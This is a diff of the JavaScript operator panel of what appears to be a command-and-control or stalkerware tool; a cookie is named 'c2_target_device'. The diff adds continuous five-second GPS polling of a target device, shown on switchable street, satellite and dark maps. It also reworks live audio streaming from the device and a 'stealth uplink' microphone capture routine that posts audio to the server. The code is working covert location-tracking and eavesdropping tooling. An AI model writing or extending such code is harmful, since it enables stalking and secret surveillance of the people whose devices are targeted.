@@ -1666,31 +1666,74 @@ function setPingBtnState(active) {
   }
 }
 
+const MAP_ENGINES = ["google", "voyager", "satellite", "dark"];
 let activeMapEngine = localStorage.getItem("map_engine") || "google";
+if (!MAP_ENGINES.includes(activeMapEngine)) activeMapEngine = "google";
 let renderedMapEngine = null;
 let lastRenderedGoogleKey = null;
+let gpsPollTimer = null;
+let lastFixKey = null;
+
+function ensureMapEngineBtn() {
+  let btn = document.getElementById("map-engine-btn");
+  if (!btn) {
+    const pingBtn = document.getElementById("ping-btn");
+    const container = pingBtn ? pingBtn.parentElement : null;
+    if (container) {
+      container.style.display = "flex";
+      container.style.flexWrap = "wrap";
+      container.style.justifyContent = "center";
+      container.style.gap = "12px";
+      if (pingBtn) pingBtn.style.margin = "0";
+      btn = document.createElement("button");
+      btn.id = "map-engine-btn";
+      btn.className = "btn";
+      btn.onclick = toggleMapEngine;
+      btn.style.cssText = "margin:0 !important; border-radius:10px !important; width:195px !important; min-width:195px !important; max-width:195px !important; height:36px !important; padding:0 10px !important; font-size:0.70rem !important; text-align:center !important;";
+      container.appendChild(btn);
+    }
+  }
+  return btn;
+}
 
 function updateMapEngineBtn() {
-  const btn = document.getElementById("map-engine-btn");
+  const btn = ensureMapEngineBtn();
   if (!btn) return;
   if (activeMapEngine === "google") {
     btn.innerHTML = "&#127757; MAP: GOOGLE_MAPS";
     btn.style.borderColor = "var(--neon-yellow)";
     btn.style.color = "var(--neon-yellow)";
     btn.style.background = "rgba(255, 255, 0, 0.06)";
-  } else {
-    btn.innerHTML = "&#128506; MAP: LEAFLET_HD";
+  } else if (activeMapEngine === "voyager") {
+    btn.innerHTML = "&#128506; MAP: STREET_HD";
     btn.style.borderColor = "var(--neon-cyan)";
     btn.style.color = "var(--neon-cyan)";
-    btn.style.background = "rgba(0, 242, 255, 0.05)";
+    btn.style.background = "rgba(0, 242, 255, 0.06)";
+  } else if (activeMapEngine === "satellite") {
+    btn.innerHTML = "&#128752; MAP: SATELLITE";
+    btn.style.borderColor = "var(--neon-green)";
+    btn.style.color = "var(--neon-green)";
+    btn.style.background = "rgba(57, 255, 20, 0.06)";
+  } else {
+    btn.innerHTML = "&#127761; MAP: DARK_CARTO";
+    btn.style.borderColor = "#a855f7";
+    btn.style.color = "#c084fc";
+    btn.style.background = "rgba(168, 85, 247, 0.08)";
   }
 }
 
 function toggleMapEngine() {
-  activeMapEngine = activeMapEngine === "google" ? "leaflet" : "google";
+  const idx = MAP_ENGINES.indexOf(activeMapEngine);
+  activeMapEngine = MAP_ENGINES[(idx + 1) % MAP_ENGINES.length];
   try { localStorage.setItem("map_engine", activeMapEngine); } catch (e) {}
   updateMapEngineBtn();
-  showToast("MAP_ENGINE: " + (activeMapEngine === "google" ? "GOOGLE_MAPS" : "LEAFLET_HD"));
+  const labels = {
+    google: "GOOGLE_MAPS",
+    voyager: "STREET_HD (CARTO)",
+    satellite: "SATELLITE (ESRI)",
+    dark: "DARK_CARTO"
+  };
+  showToast("MAP_MODE: " + (labels[activeMapEngine] || activeMapEngine));
 
   const extMapBtn = document.getElementById("ext-map-btn");
   const lat = currentLat || (extMapBtn && extMapBtn.dataset.lat) || "";
@@ -1701,20 +1744,23 @@ function toggleMapEngine() {
   }
 }
 
-function buildLeafletSrcdoc(lat, lon) {
-  return `<!DOCTYPE html><html><head><link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/><style>html,body,#map{height:100%;width:100%;margin:0;padding:0;background:#0d141c;overflow:hidden;}.leaflet-control-layers{background:rgba(8,14,22,0.92)!important;color:#00f2ff!important;border:1px solid rgba(0,242,255,0.45)!important;border-radius:8px!important;font-family:monospace!important;font-size:12px!important;box-shadow:0 0 12px rgba(0,0,0,0.6)!important;}.leaflet-control-layers-expanded{padding:8px 10px!important;}.tactical-marker-wrap{position:relative;width:0;height:0;}.radar-ping{position:absolute;top:50%;left:50%;width:44px;height:44px;margin-top:-22px;margin-left:-22px;border:2px solid #00f2ff;border-radius:50%;background:rgba(0,242,255,0.12);box-shadow:0 0 15px #00f2ff;animation:radar 1.8s infinite ease-out;pointer-events:none;}.red-pin{position:absolute;top:50%;left:50%;width:18px;height:18px;margin-top:-9px;margin-left:-9px;background-color:#ff3131;border-radius:50%;border:2px solid #ffffff;box-shadow:0 0 12px #ff3131, 0 0 24px #00f2ff;animation:pin-pulse 1.5s infinite alternate;}@keyframes radar{0%{transform:scale(0.2);opacity:1;}100%{transform:scale(2.2);opacity:0;}}@keyframes pin-pulse{0%{transform:scale(0.95);box-shadow:0 0 10px #ff3131, 0 0 20px #00f2ff;}100%{transform:scale(1.15);box-shadow:0 0 20px #ff3131, 0 0 35px #00f2ff;}}</style></head><body><div id="map"></div><script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script><script>var _m=null,_marker=null;function loadMap(){if(typeof L==='undefined'){setTimeout(loadMap,100);return;}try{_m=L.map('map',{zoomControl:true,maxZoom:21}).setView([${lat},${lon}],17);var cartoVoyager=L.tileLayer('https://{s}.basemaps.cartocdn.com/rastertiles/voyager/{z}/{x}/{y}{r}.png',{subdomains:'abcd',maxNativeZoom:19,maxZoom:21,attribution:'&copy; CARTO &copy; OpenStreetMap'});var esriSat=L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}',{maxNativeZoom:18,maxZoom:21,attribution:'&copy; Esri'});var cartoDark=L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{subdomains:'abcd',maxNativeZoom:19,maxZoom:21,attribution:'&copy; CARTO'});cartoVoyager.addTo(_m);L.control.layers({'Street (Voyager)':cartoVoyager,'Satellite (Esri)':esriSat,'Dark (CARTO)':cartoDark},null,{collapsed:true,position:'topright'}).addTo(_m);var pinIcon=L.divIcon({className:'custom-tactical-pin',html:'<div class="tactical-marker-wrap"><div class="radar-ping"></div><div class="red-pin"></div></div>',iconSize:[0,0]});_marker=L.marker([${lat},${lon}],{icon:pinIcon}).addTo(_m);setTimeout(function(){_m.invalidateSize();},200);}catch(e){console.error(e);}}window.addEventListener('message',function(ev){if(ev.data&&ev.data.type==='updateCoords'&&_m&&_marker){_marker.setLatLng([ev.data.lat,ev.data.lon]);_m.panTo([ev.data.lat,ev.data.lon],{animate:true});}});if(document.readyState==='complete'){loadMap();}else{window.addEventListener('load',loadMap);}</script></body></html>`;
+function buildLeafletSrcdoc(lat, lon, defaultLayerKey) {
+  const initialKey = defaultLayerKey || "voyager";
+  return `<!DOCTYPE html><html><head><link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/><style>html,body,#map{height:100%;width:100%;margin:0;padding:0;background:#0d141c;overflow:hidden;}.leaflet-control-layers{background:rgba(8,14,22,0.92)!important;color:#00f2ff!important;border:1px solid rgba(0,242,255,0.45)!important;border-radius:8px!important;font-family:monospace!important;font-size:12px!important;box-shadow:0 0 12px rgba(0,0,0,0.6)!important;}.leaflet-control-layers-expanded{padding:8px 10px!important;}.tactical-marker-wrap{position:relative;width:0;height:0;}.radar-ping{position:absolute;top:50%;left:50%;width:44px;height:44px;margin-top:-22px;margin-left:-22px;border:2px solid #00f2ff;border-radius:50%;background:rgba(0,242,255,0.12);box-shadow:0 0 15px #00f2ff;animation:radar 1.8s infinite ease-out;pointer-events:none;}.red-pin{position:absolute;top:50%;left:50%;width:18px;height:18px;margin-top:-9px;margin-left:-9px;background-color:#ff3131;border-radius:50%;border:2px solid #ffffff;box-shadow:0 0 12px #ff3131, 0 0 24px #00f2ff;animation:pin-pulse 1.5s infinite alternate;}@keyframes radar{0%{transform:scale(0.2);opacity:1;}100%{transform:scale(2.2);opacity:0;}}@keyframes pin-pulse{0%{transform:scale(0.95);box-shadow:0 0 10px #ff3131, 0 0 20px #00f2ff;}100%{transform:scale(1.15);box-shadow:0 0 20px #ff3131, 0 0 35px #00f2ff;}}</style></head><body><div id="map"></div><script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script><script>var _m=null,_marker=null;function loadMap(){if(typeof L==='undefined'){setTimeout(loadMap,100);return;}try{_m=L.map('map',{zoomControl:true,maxZoom:21}).setView([${lat},${lon}],17);var cartoVoyager=L.tileLayer('https://{s}.basemaps.cartocdn.com/rastertiles/voyager/{z}/{x}/{y}{r}.png',{subdomains:'abcd',maxNativeZoom:19,maxZoom:21,attribution:'&copy; CARTO &copy; OpenStreetMap'});var esriSat=L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}',{maxNativeZoom:18,maxZoom:21,attribution:'&copy; Esri'});var cartoDark=L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{subdomains:'abcd',maxNativeZoom:19,maxZoom:21,attribution:'&copy; CARTO'});var layers={voyager:cartoVoyager,satellite:esriSat,dark:cartoDark};(layers['${initialKey}']||cartoVoyager).addTo(_m);L.control.layers({'Street (Voyager)':cartoVoyager,'Satellite (Esri)':esriSat,'Dark (CARTO)':cartoDark},null,{collapsed:true,position:'topright'}).addTo(_m);var pinIcon=L.divIcon({className:'custom-tactical-pin',html:'<div class="tactical-marker-wrap"><div class="radar-ping"></div><div class="red-pin"></div></div>',iconSize:[0,0]});_marker=L.marker([${lat},${lon}],{icon:pinIcon}).addTo(_m);setTimeout(function(){_m.invalidateSize();},200);}catch(e){console.error(e);}}window.addEventListener('message',function(ev){if(ev.data&&ev.data.type==='updateCoords'&&_m&&_marker){_marker.setLatLng([ev.data.lat,ev.data.lon]);_m.panTo([ev.data.lat,ev.data.lon],{animate:true});}});if(document.readyState==='complete'){loadMap();}else{window.addEventListener('load',loadMap);}</script></body></html>`;
 }
 
 function renderMap(lat, lon, forceReload) {
   currentLat = lat;
   currentLon = lon;
+  ensureMapEngineBtn();
+  updateMapEngineBtn();
   const mapFrame = document.getElementById("map-frame");
   const mapOverlay = document.getElementById("map-overlay");
   const extMapBtn = document.getElementById("ext-map-btn");
 
   if (mapFrame) {
     if (activeMapEngine === "google") {
-      const googleKey = lat + "," + lon;
+      const googleKey = Number(lat).toFixed(5) + "," + Number(lon).toFixed(5);
       if (forceReload || renderedMapEngine !== "google" || lastRenderedGoogleKey !== googleKey) {
         mapFrame.removeAttribute("srcdoc");
         mapFrame.src = "https://maps.google.com/maps?q=" + encodeURIComponent(lat + "," + lon) + "&z=17&output=embed";
@@ -1722,17 +1768,17 @@ function renderMap(lat, lon, forceReload) {
         lastRenderedGoogleKey = googleKey;
       }
     } else {
-      if (!forceReload && renderedMapEngine === "leaflet" && mapFrame.srcdoc && mapFrame.contentWindow) {
+      if (!forceReload && renderedMapEngine === activeMapEngine && mapFrame.srcdoc && mapFrame.contentWindow) {
         try {
           mapFrame.contentWindow.postMessage({ type: "updateCoords", lat: parseFloat(lat), lon: parseFloat(lon) }, "*");
         } catch (e) {
           mapFrame.removeAttribute("src");
-          mapFrame.srcdoc = buildLeafletSrcdoc(lat, lon);
+          mapFrame.srcdoc = buildLeafletSrcdoc(lat, lon, activeMapEngine);
         }
       } else {
         mapFrame.removeAttribute("src");
-        mapFrame.srcdoc = buildLeafletSrcdoc(lat, lon);
-        renderedMapEngine = "leaflet";
+        mapFrame.srcdoc = buildLeafletSrcdoc(lat, lon, activeMapEngine);
+        renderedMapEngine = activeMapEngine;
       }
     }
     mapFrame.style.display = "block";
@@ -1790,18 +1836,31 @@ function toggleLocationPing() {
   }
 }
 
-function locateDevice() {
-  _0x6a("[REQUEST] Pinging satellites...");
-  setPingBtnState(true);
+function locateDevice(isRefresh) {
+  if (gpsPollTimer) {
+    clearTimeout(gpsPollTimer);
+    gpsPollTimer = null;
+  }
+  if (!isRefresh) {
+    lastFixKey = null;
+    _0x6a("[REQUEST] Live satellite tracking engaged...");
+    setPingBtnState(true);
+  }
   fetch("/gps/locate?json=true")
     .then(res => res.json())
     .then(data => {
+      if (!isGpsActive) return;
       if (data.success) {
-        if (isGpsActive) {
-          updateCoordDisplay(data.lat, data.lon, true);
-          renderMap(data.lat, data.lon);
-          _0x6a("[SUCCESS] Fix acquired: " + data.lat + ", " + data.lon);
+        updateCoordDisplay(data.lat, data.lon, true);
+        renderMap(data.lat, data.lon);
+        const fixKey = Number(data.lat).toFixed(5) + "," + Number(data.lon).toFixed(5);
+        if (fixKey !== lastFixKey) {
+          lastFixKey = fixKey;
+          _0x6a("[LIVE_FIX] Coordinates updated: " + data.lat + ", " + data.lon);
         }
+        gpsPollTimer = setTimeout(() => {
+          if (isGpsActive) locateDevice(true);
+        }, 5000);
       } else {
         setPingBtnState(false);
         updateCoordDisplay(null, null, false, data.message);
@@ -1810,13 +1869,25 @@ function locateDevice() {
       }
     })
     .catch(() => {
-      setPingBtnState(false);
-      updateCoordDisplay(null, null, false, "SIGNAL_DISRUPTED");
-      _0x6a("[FATAL] Network error during triangulation");
+      if (!isGpsActive) return;
+      if (!isRefresh) {
+        setPingBtnState(false);
+        updateCoordDisplay(null, null, false, "SIGNAL_DISRUPTED");
+        _0x6a("[FATAL] Network error during triangulation");
+      } else {
+        gpsPollTimer = setTimeout(() => {
+          if (isGpsActive) locateDevice(true);
+        }, 7000);
+      }
     });
 }
 
 function terminateGpsTracking() {
+  if (gpsPollTimer) {
+    clearTimeout(gpsPollTimer);
+    gpsPollTimer = null;
+  }
+  lastFixKey = null;
   setPingBtnState(false);
   _0x6a("[TERMINATE] Disconnecting from GPS satellites & map...");
 
@@ -1901,7 +1972,7 @@ function toggleStealth() {
     });
 }
 
-// Low-Latency VoIP WebSocket + Continuous Ring-Buffer Web Audio Engine
+// Low-Latency Continuous Ring-Buffer HTTP Delta Audio Engine
 let liveAudioCtx = null;
 let livePlayerNode = null;
 let liveRingBuf = null;
@@ -1914,16 +1985,6 @@ let livePrevInSample = 0;
 let liveResampleFrac = 0;
 let liveAudioCursor = 0;
 let liveSessionId = 0;
-let liveAudioWs = null;
-let liveWsFallbackTimer = null;
-
-function getActiveDeviceId() {
-  const params = new URLSearchParams(window.location.search);
-  const q = params.get('deviceId');
-  if (q) return q;
-  const match = document.cookie.match(/(?:^|; )c2_target_device=([^;]*)/);
-  return match ? decodeURIComponent(match[1]) : null;
-}
 
 function initLiveRingPlayer(ctx) {
   const ringCap = Math.max(65536, ctx.sampleRate * 3);
@@ -1982,19 +2043,6 @@ function initLiveRingPlayer(ctx) {
 }
 
 function stopLiveAudioContext() {
-  if (liveWsFallbackTimer) {
-    clearTimeout(liveWsFallbackTimer);
-    liveWsFallbackTimer = null;
-  }
-  if (liveAudioWs) {
-    try {
-      if (liveAudioWs.readyState === WebSocket.OPEN) {
-        liveAudioWs.send(JSON.stringify({ type: 'audio_stop' }));
-      }
-      liveAudioWs.close();
-    } catch (e) {}
-    liveAudioWs = null;
-  }
   if (livePlayerNode) {
     try { livePlayerNode.disconnect(); } catch (e) {}
     livePlayerNode = null;
@@ -2067,78 +2115,17 @@ function schedulePcmAudio(arrayBuffer) {
   return scheduleRawPcmFrame(arrayBuffer, 8, arrayBuffer.byteLength - 8);
 }
 
-function startWsAudioStream(sessionId) {
-  const deviceId = getActiveDeviceId();
-  if (!deviceId || !window.WebSocket) return false;
-
-  const proto = window.location.protocol === 'https:' ? 'wss://' : 'ws://';
-  const wsUrl = proto + window.location.host + '/ws?role=browser&deviceId=' + encodeURIComponent(deviceId);
-  let wsGotFrames = false;
-  let fellBack = false;
-
-  const triggerHttpFallback = () => {
-    if (fellBack || !_ac || sessionId !== liveSessionId) return;
-    fellBack = true;
-    if (liveAudioWs) {
-      try { liveAudioWs.close(); } catch (e) {}
-      liveAudioWs = null;
-    }
-    pollAudioChunk(sessionId);
-  };
-
-  try {
-    const ws = new WebSocket(wsUrl);
-    ws.binaryType = 'arraybuffer';
-    liveAudioWs = ws;
-
-    ws.onopen = () => {
-      if (!_ac || sessionId !== liveSessionId) {
-        ws.close();
-        return;
-      }
-      ws.send(JSON.stringify({ type: 'audio_start' }));
-    };
-
-    ws.onmessage = (ev) => {
-      if (!_ac || sessionId !== liveSessionId) return;
-      if (ev.data instanceof ArrayBuffer && ev.data.byteLength >= 2) {
-        if (!wsGotFrames) {
-          wsGotFrames = true;
-          if (liveWsFallbackTimer) {
-            clearTimeout(liveWsFallbackTimer);
-            liveWsFallbackTimer = null;
-          }
-        }
-        scheduleRawPcmFrame(ev.data, 0, ev.data.byteLength);
-      }
-    };
-
-    ws.onerror = () => triggerHttpFallback();
-    ws.onclose = () => {
-      if (!wsGotFrames) triggerHttpFallback();
-    };
-
-    // Wait up to 4.5s for first WS frame before falling back to HTTP cursor polling
-    liveWsFallbackTimer = setTimeout(() => {
-      if (!wsGotFrames) triggerHttpFallback();
-    }, 4500);
-    return true;
-  } catch (e) {
-    return false;
-  }
-}
-
 async function pollAudioChunk(sessionId) {
   const isProxy = window.location.pathname.startsWith('/proxy');
-  while (_ac && sessionId === liveSessionId && !liveAudioWs) {
+  while (_ac && sessionId === liveSessionId) {
     let delayMs = isProxy ? 40 : 120;
     try {
       const url = '/audio/chunk?format=pcm&cursor=' + liveAudioCursor + '&t=' + Date.now();
       const res = await fetch(url);
-      if (!_ac || sessionId !== liveSessionId || liveAudioWs) break;
+      if (!_ac || sessionId !== liveSessionId) break;
       if (res.ok) {
         const buf = await res.arrayBuffer();
-        if (!_ac || sessionId !== liveSessionId || liveAudioWs) break;
+        if (!_ac || sessionId !== liveSessionId) break;
         const samples = schedulePcmAudio(buf);
         if (samples === 0) {
           delayMs = 150;
@@ -2152,7 +2139,7 @@ async function pollAudioChunk(sessionId) {
       console.warn("Audio chunk fetch notice:", e);
       delayMs = 400;
     }
-    if (!_ac || sessionId !== liveSessionId || liveAudioWs) break;
+    if (!_ac || sessionId !== liveSessionId) break;
     await new Promise(r => setTimeout(r, delayMs));
   }
 }
@@ -2195,10 +2182,7 @@ async function toggleLiveAudio() {
       btn.style.background = 'rgba(255, 49, 49, 0.05)';
     }
     showToast("VIRTUAL_COMM: Audio uplink engaged");
-    const useWs = (window.location.pathname.startsWith('/proxy') || window.location.protocol === 'https:') && startWsAudioStream(currentSession);
-    if (!useWs) {
-      pollAudioChunk(currentSession);
-    }
+    pollAudioChunk(currentSession);
   }
 }
 
@@ -2245,21 +2229,15 @@ async function startStealthUplink() {
     const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
     const audioCtx = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: 16000 });
     const source = audioCtx.createMediaStreamSource(stream);
-    const processor = audioCtx.createScriptProcessor(2048, 1, 1);
+    const processor = audioCtx.createScriptProcessor(4096, 1, 1);
     let injectInFlight = false;
     processor.onaudioprocess = (e) => {
+      if (injectInFlight) return;
       const inputData = e.inputBuffer.getChannelData(0);
       const pcmData = new Int16Array(inputData.length);
       for (let i = 0; i < inputData.length; i++) {
         pcmData[i] = Math.max(-32768, Math.min(32767, inputData[i] * 32768));
       }
-      if (liveAudioWs && liveAudioWs.readyState === WebSocket.OPEN) {
-        try {
-          liveAudioWs.send(pcmData.buffer);
-          return;
-        } catch (err) {}
-      }
-      if (injectInFlight) return;
       injectInFlight = true;
       fetch('/audio/inject', {
         method: 'POST',
